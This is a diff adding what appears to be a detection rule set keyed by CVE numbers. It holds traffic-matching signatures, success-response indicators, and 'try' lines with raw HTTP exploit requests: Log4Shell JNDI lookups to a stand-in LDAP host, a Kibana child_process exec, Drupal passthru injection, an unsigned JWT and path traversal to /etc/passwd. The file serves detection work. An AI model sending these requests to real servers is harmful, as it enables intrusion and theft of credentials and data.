+CVE-2021-44228  http.header; content:"$|7b|"; fast_pattern; pcre:"/\$\{(?:jndi|[^\r\n]{0,80}\$\{[^\r\n]{0,40}\})[^\r\n]{0,200}\x3a/i";
+CVE-2021-44228  http.cookie; content:"$|7b|"; fast_pattern; pcre:"/\$\{(?:jndi|[^\r\n]{0,80}\$\{[^\r\n]{0,40}\})[^\r\n]{0,200}\x3a/i";
+CVE-2021-44228  http.uri; content:"$|7b|jndi|3a|"; nocase; fast_pattern;
+CVE-2021-44228  http.uri; content:"$|7b|"; fast_pattern; pcre:"/\$\{[^\r\n]{0,40}\$\{(?:lower|upper|env|sys|\x3a|date)[^\r\n]{0,100}(?:ldap|rmi|dns|\x3a\/\/)/i";
+CVE-2021-44228  http.request_body; url_decode; content:"$|7b|"; fast_pattern; pcre:"/\$\{(?:jndi\x3a|[^\r\n]{0,40}\$\{(?:lower|upper|env|sys|\x3a|date)[^\r\n]{0,100}(?:ldap|rmi|dns|\x3a\/\/))/i";
+CVE-2021-45046  http.header; content:"$|7b|jndi|3a|"; nocase; fast_pattern; content:"#"; distance:0; within:60;
+CVE-2021-45046  http.uri; content:"$|7b|jndi|3a|"; nocase; fast_pattern; content:"#"; distance:0; within:60;
+CVE-2022-29464  http.uri; content:"/fileupload/"; nocase; http.request_body; content:"name=|22|../"; nocase; fast_pattern;
+CVE-2022-33891  http.uri; content:"doAs="; nocase; fast_pattern; pcre:"/[?&]doAs=[^&]*[`\x3b|$]/i";
+CVE-2023-0669   http.uri; content:"/goanywhere/lic/accept"; nocase; fast_pattern; http.request_body; content:"bundle="; nocase;
+CVE-2024-4577   http.uri.raw; content:"%ad"; nocase; pcre:"/\?(?:[^\s]*(?:\+|%20|&))?%ad[a-z](?:\+|%20)/i";
+CVE-2025-24813  http.method; content:"PUT"; http.uri; content:".session"; nocase; endswith; fast_pattern; http.header_names; content:"|0d 0a|Content-Range|0d 0a|"; nocase;
+CVE-2025-2746   http.uri; content:"/SyncServer.asmx"; nocase; fast_pattern; http.request_body; content:"UsernameToken"; content:!"Password"; content:"stagingTaskData";
+CVE-2025-2747   http.uri; content:"/SyncServer.asmx"; nocase; fast_pattern; http.request_body; content:"UsernameToken"; content:"stagingTaskData"; pcre:"/<(?:wsse\x3a)?Username>\w{6,12}</";
+CVE-2025-55182  http.request_body; content:"__proto__"; content:"resolved_model"; fast_pattern;
+CVE-2025-55182  http.header_names; content:"|0d 0a|Next-Action|0d 0a|"; nocase; fast_pattern; http.request_body; content:"constructor"; content:"$";
+CVE-2026-142748 http.uri.raw; content:"/(X(A))/"; nocase; fast_pattern; content:"%E2%80%A8"; nocase; distance:0;
+CVE-2014-0780   http.uri.raw; content:"../../"; content:"boot.ini"; nocase; distance:0; fast_pattern;
+CVE-2015-3035   http.uri.raw; content:"/login/../.."; nocase; fast_pattern;
+CVE-2015-7450   http.header; content:"urn|3a|AdminService"; nocase; http.request_body; content:"rO0AB"; fast_pattern;
+CVE-2016-6277   http.uri; content:"/cgi-bin/|3b|"; nocase; fast_pattern;
+CVE-2017-16651  http.request_body; url_decode; content:"_timezone["; nocase; fast_pattern;
+CVE-2019-19781  http.uri.raw; content:"/vpns/"; nocase; fast_pattern; pcre:"/\/vpn\/(?:\.|%2e){2}(?:\/|%2f)vpns\//i";
+CVE-2019-20085  http.uri.raw; content:"/.."; startswith; fast_pattern; pcre:"/^\/(?:\.\.(?:\/|%2f)){3}/i";
+CVE-2019-9082   http.uri; content:"invokefunction"; nocase; fast_pattern; content:"function="; nocase; distance:0;
+CVE-2019-9082   http.uri; content:"s=captcha"; nocase; http.request_body; content:"_method=__construct"; nocase; fast_pattern;
+CVE-2020-10148  http.uri; content:".i18n.ashx"; nocase; fast_pattern;
+CVE-2020-25223  http.uri; content:"/var"; http.request_body; content:"|22|SID|22|"; fast_pattern; pcre:"/\x22SID\x22\s*\x3a\s*\x22[^\x22]*\|/";
+CVE-2020-5410   http.uri.raw; content:"..%252f"; nocase; fast_pattern; pcre:"/(?:\.\.%252f){2}/i";
+CVE-2020-5722   http.uri; content:"/cgi"; http.request_body; content:"action=sendPasswordEmail"; nocase; fast_pattern; pcre:"/user_name=[^&]*(?:'|%27)/i";
+CVE-2020-8644   http.uri; content:"inc=core_auth"; nocase; http.request_body; content:"username="; pcre:"/username=(?:\{\{|%7b%7b)/i";
+CVE-2021-26085  http.uri.raw; content:"/_/|3b|/"; fast_pattern; content:"-INF/"; nocase; distance:0;
+CVE-2021-26086  http.uri.raw; content:"/_/|3b|/"; fast_pattern; content:"-INF/"; nocase; distance:0;
+CVE-2021-39144  http.request_body; content:"<dynamic-proxy"; nocase; fast_pattern; content:"java."; nocase; distance:0;
+CVE-2023-27350  http.uri; content:"/app"; http.request_body; content:"scriptBody="; fast_pattern; pcre:"/scriptBody=[^&]*(?:java|exec|Runtime)/i";
+CVE-2023-36845  http.uri; content:"PHPRC="; fast_pattern;
+CVE-2024-20767  http.uri; content:"/pms?"; nocase; content:"file_name="; nocase; distance:0; fast_pattern; pcre:"/file_name=[^&]*\.\.\//i";
+CVE-2024-20767  http.uri; content:"/servermanager.cfc?method=getHeartBeat"; nocase; fast_pattern;
+CVE-2024-23692  http.uri; content:"{."; pcre:"/\{\.(?:exec|\?cmd|cookie|save|load|add header)/i"; content:"search="; nocase; fast_pattern;
+CVE-2024-28995  http.uri; content:"InternalDir="; nocase; fast_pattern; pcre:"/InternalDir=[^&]*\.\./i";
+CVE-2024-29059  http.header; content:"__RequestVerb|3a|"; nocase; fast_pattern;
+CVE-2025-31125  http.uri; content:"/@fs/"; fast_pattern; pcre:"/\/@fs\/[^?]*\?[^?\r\n]*\?/";
+CVE-2025-54068  http.request_body; content:"components"; content:"GuzzleHttp"; fast_pattern; content:"|22|class|22|";
+CVE-2026-110447 http.uri.raw; content:"/richdocumentscode/proxy.php"; nocase; fast_pattern; pcre:"/(?:\$|%24)(?:\(|%28)|`|%60/i";
+
+# The templates only ask a harmless question here, so these are the attacks as they are known.
+
+CVE-2019-7609   try POST /api/timelion/run HTTP/1.1\r\nHost: a\r\nContent-Length: 102\r\n\r\n{"sheet":[".es(*).props(label.__proto__.env.AAAA='require(\"child_process\").exec(\"id\");process.exit()//')"]}
+CVE-2021-26855  try GET /ecp/y.js HTTP/1.1\r\nHost: a\r\nCookie: X-BEResource=localhost/owa/auth/logon.aspx?~1941962754\r\n\r\n
+CVE-2022-35405  try POST /xmlrpc HTTP/1.1\r\nHost: a\r\nContent-Length: 160\r\n\r\n<methodCall><params><value><ex:serializable xmlns:ex="http://ws.apache.org/xmlrpc/namespaces/extensions">rO0ABXNy</ex:serializable></value></params></methodCall>
+CVE-2023-29357  try GET /_api/web/siteusers HTTP/1.1\r\nHost: a\r\nAuthorization: Bearer eyJhbGciOiJub25lIn0.eyJhdWQiOiIwIn0.\r\n\r\n
+CVE-2023-4966   try GET /oauth/idp/.well-known/openid-configuration HTTP/1.1\r\nHost: a{24576}\r\n\r\n
+CVE-2012-1823   try GET /index.php?-s HTTP/1.1\r\nHost: a\r\n\r\n
+CVE-2018-7602   try GET /?q=node/1/delete&destination=node?q[%23post_render][]=passthru HTTP/1.1\r\nHost: a\r\n\r\n
+CVE-2019-9874   try POST /sitecore/shell/Applications/x.aspx HTTP/1.1\r\nHost: a\r\nContent-Length: 35\r\n\r\n__CSRFTOKEN=%2FwEyAAEAAAD%2F%2F%2F8
+CVE-2020-17530  try POST /index.action HTTP/1.1\r\nHost: a\r\nContent-Length: 35\r\n\r\nid=%25%7b(%23a%3d%40java.lang.Runti
+CVE-2021-44228  try GET /?x=${${lower:j}ndi:${lower:l}dap://a.example/x} HTTP/1.1\r\nHost: a\r\n\r\n
+CVE-2021-44228  try POST /login HTTP/1.1\r\nHost: a\r\nContent-Length: 38\r\n\r\nuser=%24%7bjndi%3aldap://a.example/x%7d
+
+# The templates for these only read a version number. The attacks are described in public reports.
+
+CVE-2017-5689   http.header; content:"Digest"; nocase; content:"response=|22 22|"; nocase; distance:0; fast_pattern;
+CVE-2017-5689   try GET /index.htm HTTP/1.1\r\nHost: a\r\nAuthorization: Digest username="admin", realm="Digest:1", nonce="a", uri="/index.htm", response="", qop=auth\r\n\r\n
+CVE-2017-7269   http.method; content:"PROPFIND"; http.header; content:"If|3a| <http"; nocase; content:"locktoken"; nocase; distance:0; fast_pattern;
+CVE-2017-7269   try PROPFIND / HTTP/1.1\r\nHost: a\r\nIf: <http://localhost/aaaaaaa> (Not <locktoken:write1>) <http://localhost/bbbbbbbb>\r\n\r\n
+CVE-2019-11581  http.uri; content:"/ContactAdministrators"; nocase; fast_pattern; http.request_body; url_decode; content:"getClass"; nocase;
+CVE-2019-11581  try POST /secure/ContactAdministrators.jspa HTTP/1.1\r\nHost: a\r\nContent-Length: 35\r\n\r\nsubject=$i18n.getClass().forName(1)
+CVE-2019-5418   http.accept; content:"../"; content:"|7b 7b|"; distance:0; fast_pattern;
+CVE-2019-5418   try GET /any HTTP/1.1\r\nHost: a\r\nAccept: ../../../../etc/passwd{{\r\n\r\n
+CVE-2020-0618   http.uri; content:"/ReportViewer.aspx"; nocase; http.request_body; content:"NavigationCorrector"; nocase; fast_pattern; content:"ViewState="; nocase; distance:0;
+CVE-2020-0618   try POST /ReportServer/pages/ReportViewer.aspx HTTP/1.1\r\nHost: a\r\nContent-Length: 83\r\n\r\nNavigationCorrector$PageState=NeedsCorrection&NavigationCorrector$ViewState=AAEAAAD
+CVE-2021-22205  http.method; content:"POST"; http.request_body; content:"AT&TFORM"; fast_pattern; content:"(metadata"; distance:0;
+CVE-2021-22205  try POST /uploads/user HTTP/1.1\r\nHost: a\r\nContent-Length: 58\r\n\r\nAT&TFORM....DJVUINFO....ANTa....(metadata (Copyright "x"))
+CVE-2022-47966  http.uri; pcre:"/\/(?:SamlResponseServlet|samlLogin)/i"; http.request_body; url_decode; content:"SAMLResponse="; nocase; fast_pattern; base64_decode:relative; base64_data; content:"xalan"; nocase;
+CVE-2022-47966  try POST /SamlResponseServlet HTTP/1.1\r\nHost: a\r\nContent-Length: 237\r\n\r\nSAMLResponse=PHNhbWxwOlJlc3BvbnNlPjxkczpUcmFuc2Zvcm0gQWxnb3JpdGhtPSJodHRwOi8vd3d3LnczLm9yZy9UUi8xOTk5L1JFQy14c2x0LTE5OTkxMTE2Ij48eHNsOnN0eWxlc2hlZXQgeG1sbnM6b2I9Imh0dHA6Ly94bWwuYXBhY2hlLm9yZy94YWxhbi9qYXZhL2phdmEubGFuZy5PYmplY3QiPg%3D%3D
+CVE-2023-3519   http.uri; content:"/gwtest/formssso"; nocase; fast_pattern; pcre:"/[?&]target=[^&]{100}/i";
+CVE-2023-3519   try GET /gwtest/formssso?event=start&target=A{200} HTTP/1.1\r\nHost: a\r\n\r\n
+CVE-2024-1212   http.uri; content:"/access/"; startswith; http.header; content:"Basic J"; fast_pattern; pcre:"/^Authorization\x3a\s*Basic\s+J[w-z0-9+\/]/mi";
+CVE-2025-22457  http.header; content:"X-Forwarded-For|3a|"; nocase; fast_pattern; pcre:"/^X-Forwarded-For\x3a\s*[\d.]{100}/mi";
+CVE-2025-22457  try GET /dana-na/auth/url_default/welcome.cgi HTTP/1.1\r\nHost: a\r\nX-Forwarded-For: 1{2000}\r\n\r\n
+CVE-2025-59287  http.request_body; content:"SynchronizationUpdateErrorsKey"; nocase; fast_pattern; content:"AAEAAAD"; distance:0;
+CVE-2025-59287  try POST /ReportingWebService/ReportingWebService.asmx HTTP/1.1\r\nHost: a\r\nContent-Length: 71\r\n\r\n<string>SynchronizationUpdateErrorsKey=AAEAAAD/////AQAAAAAAAAA</string>
+CVE-2025-68613  http.uri; content:"/rest/workflows"; nocase; http.request_body; content:"={{"; pcre:"/=\{\{[^}]{0,500}(?:mainModule|child_process|constructor\s*\(|this\.process)/"; content:"process"; fast_pattern;
+CVE-2025-68613  try POST /rest/workflows HTTP/1.1\r\nHost: a\r\nContent-Length: 78\r\n\r\n{"value":"={{ (function(){ return this.process.mainModule.require(1) })() }}"}
+
+# What a server only answers if the attack worked, whatever the attacker wanted. rules/loot.rules has more signs.
+
+CVE-2010-2861   worked content:"rdspassword="; content:"encrypted=";
+CVE-2017-7921   worked content:"<firmwareVersion>"; content:"<deviceName>";
+CVE-2018-13379  worked content:"fgt_lang"; content:"|00 00 00 00|"; distance:0;
+CVE-2019-1653   worked content:"sysconfig"; content:"PASSWD"; nocase;
+CVE-2020-8657   worked content:"successfully inserted";
+CVE-2021-34473  worked content:"OwaADUserNotFoundException";
+CVE-2021-37415  worked content:"|22|has_more_rows|22|"; content:"|22|start_index|22|";
+CVE-2021-38647  worked content:"StdOut>"; content:"ReturnCode>0<";
+CVE-2022-0342   worked content:"interface-name"; content:"username";
+CVE-2022-1388   worked content:"|22|commandResult|22|";
+CVE-2022-46169  worked content:"|22|local_data_id|22 3a|"; content:"|22|value|22 3a|";
+CVE-2023-23752  worked content:"|22|attributes|22 3a|"; content:"|22|password|22 3a|"; content:"|22|dbprefix|22 3a|";
+CVE-2023-26360  worked content:"password="; content:"encrypted=";
+CVE-2023-28432  worked content:"|22|MINIO_";
+CVE-2023-32315  worked content:"openfire.log"; content:"jivesoftware";
+CVE-2023-4966   worked bsize:>30000; content:"|22|issuer|22|"; content:"|00 00 00 00|"; distance:0;
+CVE-2024-20439  worked content:"|22|job_name|22 3a|"; content:"|22|current_status|22 3a|";
+CVE-2024-27198  worked content:"buildNumber"; content:"internalId";
+CVE-2024-27199  worked content:"Debug Logging"; content:"CPU & Memory Usage";
+CVE-2024-28987  worked content:"displayClient"; content:"shortDetail";
+CVE-2024-3272   worked content:"<auth_state>1</auth_state>";
+CVE-2024-3273   worked content:"<auth_state>1</auth_state>";
+CVE-2024-38475  worked content:"SQLite format 3"; startswith;
+CVE-2024-57727  worked content:"<SimpleSuite";
+CVE-2024-5910   worked content:"Admin password restored";
+CVE-2024-8963   worked content:"Cloud Services Appliance"; content:"Set Password";
+CVE-2025-31161  worked content:"<user_list_subitem>";
+CVE-2025-5777   worked content:"<InitialValue>"; pcre:"/<InitialValue>[^<]*[^\x20-\x7e\r\n<]/";
+CVE-2025-61757  worked content:"Script Compilation Successful";
+CVE-2025-64446  worked content:"|22|can_clone|22 3a|"; content:"|22|accprofile|22 3a|";
